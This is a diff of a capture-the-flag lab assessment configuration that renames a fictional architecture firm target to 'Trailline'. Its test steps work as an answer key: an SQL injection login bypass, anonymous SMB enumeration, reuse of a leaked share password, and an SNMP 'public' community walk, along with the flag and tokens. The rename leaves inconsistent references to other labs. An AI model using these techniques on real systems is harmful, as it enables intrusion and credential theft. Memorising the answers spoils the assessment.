@@ -1,4 +1,4 @@
-title: Kestrel Architecture Studio - Mock Final
+title: Trailline - Mock Final
 category: assessment
 difficulty: advanced
 estimated_time: 180
@@ -19,7 +19,7 @@ learning_concepts:
   - "security assessment"
   - "evidence collection"
   - "reporting"
-  - "kestrel architecture studio - mock final"
+  - "trailline architecture studio - mock final"
   - "all hosts and services exposed on the"
 competency_tags:
   - "assessment.final_architecture_mock"
@@ -61,15 +61,15 @@ week: 15
 flag: "OCR{dr4ft_bluepr1nt_t4lon}"
 
 scenario: |
-  Kestrel Architecture Studio is a twelve-person architecture firm in
+  Trailline is a twelve-person architecture firm in
   Portland, Oregon. Their in-house IT generalist resigned in early 2025
-  and the firm has been running on managed services since. Kestrel
+  and the firm has been running on managed services since. Trailline
   retained your firm to identify any exposed systems still reachable
   from outside the studio network.
 
   The mock final is your live-fire review. The skills are the same
-  three you practiced in the Atlas Distribution lab and will use again
-  on the Pinecrest final exam. The order in which the three tokens
+  three you practiced in the Trailline lab and will use again
+  on the Trailline final exam. The order in which the three tokens
   drop is different, the company is different, the file server
   contents are different, and the web application is different.
   No workbook, no hints. 180 minutes. Submit all three flags to pass.
@@ -98,16 +98,16 @@ assessment_workbook_exemption: "Instructor-led assessment; no student workbook i
 assessment_hint_exemption: "No hints by design; the instructor provides support on request."
 topology:
   nodes:
-    - id: "kestrel-portal"
-      label: "Kestrel Project CMS"
+    - id: "trailline-portal"
+      label: "Trailline Project CMS"
       type: "server"
       ip_offset: "10"
       ports: [80]
       services: ["Flask"]
       x: 1
       y: 1
-    - id: "kestrel-fs"
-      label: "Kestrel File Server"
+    - id: "trailline-fs"
+      label: "Trailline File Server"
       type: "server"
       ip_offset: "11"
       ports: [139, 445, "161/udp"]
@@ -116,55 +116,55 @@ topology:
       y: 1
   edges:
     - from: "attacker"
-      to: "kestrel-portal"
+      to: "trailline-portal"
       label: "HTTP:80"
       access: "direct"
     - from: "attacker"
-      to: "kestrel-fs"
+      to: "trailline-fs"
       label: "SMB:445 / SNMP:161"
       access: "direct"
 
 troubleshooting: "If the target is unreachable, confirm the lab is running and use the hostname shown in the exercise. If a command returns an unexpected error, check the port, path, and credentials before assuming the technique failed. Report a persistent technical failure to the instructor so it is not mistaken for learning difficulty."
-defensive_takeaways: "Disable unused services, enforce key-based SSH with least privilege, and alert on unexpected authentication or command execution. In this lab, apply that to kestrel architecture studio - mock final and record the evidence before recommending the fix."
+defensive_takeaways: "Disable unused services, enforce key-based SSH with least privilege, and alert on unexpected authentication or command execution. In this lab, apply that to trailline architecture studio - mock final and record the evidence before recommending the fix."
 test:
   steps:
     - name: "Portal homepage responds"
-      command: "curl -s -o /dev/null -w '%{http_code}' http://{target.kestrel-portal}/"
+      command: "curl -s -o /dev/null -w '%{http_code}' http://{target.trailline-portal}/"
       expect: "200"
       timeout: 15
 
     - name: "Robots.txt discloses staff path"
-      command: "curl -s http://{target.kestrel-portal}/robots.txt | grep -c '/staff/'"
+      command: "curl -s http://{target.trailline-portal}/robots.txt | grep -c '/staff/'"
       expect: "1"
       timeout: 15
 
     - name: "SQLi bypass on staff portal yields token 1"
-      command: "curl -s -c /tmp/kestrel_jar -b /tmp/kestrel_jar -L -d \"username=admin&password=anything' OR '1'='1\" http://{target.kestrel-portal}/staff/login | grep -o 'token=dr4ft'"
+      command: "curl -s -c /tmp/trailline_jar -b /tmp/trailline_jar -L -d \"username=admin&password=anything' OR '1'='1\" http://{target.trailline-portal}/staff/login | grep -o 'token=dr4ft'"
       expect: "token=dr4ft"
       timeout: 20
 
     - name: "SMB port responds"
-      command: "nmap -p 445 --open {target.kestrel-fs} 2>&1 | grep -c '445.*open'"
+      command: "nmap -p 445 --open {target.trailline-fs} 2>&1 | grep -c '445.*open'"
       expect: "1"
       timeout: 15
 
     - name: "Anonymous SMB lists studio-shared"
-      command: "smbclient -L //{target.kestrel-fs} -N 2>&1 | grep -c 'studio-shared'"
+      command: "smbclient -L //{target.trailline-fs} -N 2>&1 | grep -c 'studio-shared'"
       expect: "1"
       timeout: 15
 
     - name: "Inventory doc leaks studio_archivist credentials"
-      command: "smbclient //{target.kestrel-fs}/studio-shared -N -c 'get IT_Inventory_2025.txt /tmp/kestrel_inv.txt' 2>&1 && grep -o 'Arch_K3str3l_2024#' /tmp/kestrel_inv.txt"
+      command: "smbclient //{target.trailline-fs}/studio-shared -N -c 'get IT_Inventory_2025.txt /tmp/trailline_inv.txt' 2>&1 && grep -o 'Arch_K3str3l_2024#' /tmp/trailline_inv.txt"
       expect: "Arch_K3str3l_2024#"
       timeout: 15
 
     - name: "Token 2 retrievable from project-archive with creds"
-      command: "smbclient //{target.kestrel-fs}/project-archive -U studio_archivist%Arch_K3str3l_2024# -c 'get closed_projects_index.txt /tmp/kestrel_arch.txt' 2>&1 && grep -o 'token=bluepr1nt' /tmp/kestrel_arch.txt"
+      command: "smbclient //{target.trailline-fs}/project-archive -U studio_archivist%Arch_K3str3l_2024# -c 'get closed_projects_index.txt /tmp/trailline_arch.txt' 2>&1 && grep -o 'token=bluepr1nt' /tmp/trailline_arch.txt"
       expect: "token=bluepr1nt"
       timeout: 15
 
     - name: "Token 3 retrievable from SNMP sysContact"
-      command: "snmpwalk -v2c -c public {target.kestrel-fs} 1.3.6.1.2.1.1.4.0 2>&1 | grep -o 'token=t4lon'"
+      command: "snmpwalk -v2c -c public {target.trailline-fs} 1.3.6.1.2.1.1.4.0 2>&1 | grep -o 'token=t4lon'"
       expect: "token=t4lon"
       timeout: 20
 
